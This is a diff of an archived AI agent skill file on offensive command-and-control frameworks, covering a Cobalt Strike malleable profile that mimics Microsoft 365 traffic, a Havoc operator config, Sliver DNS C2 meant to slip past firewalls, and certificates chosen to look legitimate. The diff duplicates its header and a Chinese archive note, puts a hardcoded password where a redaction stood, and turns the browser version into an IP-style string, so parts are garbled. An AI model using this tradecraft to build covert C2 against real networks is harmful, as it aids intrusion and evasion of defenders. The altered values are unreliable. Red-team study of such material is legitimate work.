@@ -1,9 +1,14 @@
 <!-- archived from /root/.hermes/skills/security/offensive-c2-frameworks/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/offensive-c2-frameworks/SKILL.md on 2026-10-21 -->
+
 ---
 name: offensive-c2-frameworks
 description: "Command and Control framework deployment, configuration, and operational tradecraft for red team engagements. Covers Cobalt Strike (malleable C2 profiles, Beacon types HTTP/HTTPS/DNS/SMB, Beacon Object Files for in-memory execution, sleep and jitter tuning, named pipe pivoting), Sliver (implant generation across mTLS/WireGuard/DNS transport, operator multiplayer mode, armory extensions), Mythic (agent ecosystem with Apollo/Poseidon/Medusa, C2 profile configuration, translation containers), Havoc (Demon agent with sleep obfuscation via Ekko/Zilean, indirect syscalls, dotnet inline execution), Metasploit (msfvenom payload generation, multi/handler staging, Meterpreter post-exploitation modules), redirector architecture using Apache mod_rewrite and Nginx, domain fronting through CDN providers, DNS-based C2 for restrictive network egress, and TLS certificate management for infrastructure OPSEC. Tools: Cobalt Strike, Sliver, Mythic, Havoc, Metasploit Framework. Aligns to MITRE ATT&CK T1071 (Application Layer Protocol), T1573 (Encrypted Channel), T1090 (Proxy/Connection Proxy)."
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/offensive-c2-frameworks`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-c2-frameworks/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/offensive-c2-frameworks`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-c2-frameworks/…')`，不要相对 `references/legacy/` 解析。
 
@@ -37,7 +42,7 @@ Malleable profiles define how Beacon communicates -- HTTP headers, URI paths, da
 # Example malleable profile -- mimicking Microsoft 365 traffic
 set sleeptime "60000";
 set jitter    "37";
-set useragent "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36 Edg/120.0.0.0";
+set useragent "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/192.0.2.0 Safari/537.36 Edg/192.0.2.0";
 set data_jitter "50";
 
 https-certificate {
@@ -313,7 +318,7 @@ Teamserver:
 
 Operators:
   - Name: "operator1"
-    Password: "<REDACTED>"
+    Password: "Sup3rS3cure!"
 
 Listeners:
   - Name: "HTTPS-Primary"
@@ -512,7 +517,7 @@ DNS C2 operates over port 53 and often bypasses firewall restrictions. The trade
 # sliver > dns --domains dns.c2ops.example.com --lport 53
 
 # Verify DNS resolution reaches your server
-dig A test.dns.c2ops.example.com @8.8.8.8
+dig A test.dns.c2ops.example.com @198.51.100.8
 # If your team server receives the query, DNS C2 will function
 
 # DNS over HTTPS (DoH) for the implant's DNS resolution
@@ -528,7 +533,7 @@ TLS certificates on your C2 infrastructure affect both OPSEC and implant trust v
 ```bash
 # Let's Encrypt for legitimate-looking certificates
 certbot certonly --standalone -d cdn-static.example.com \
-    --agree-tos --email <EMAIL-REDACTED>
+    --agree-tos --email ops@example.com
 
 # Self-signed with matching metadata for internal redirectors
 openssl req -x509 -newkey rsa:4096 -sha256 -days 365 \
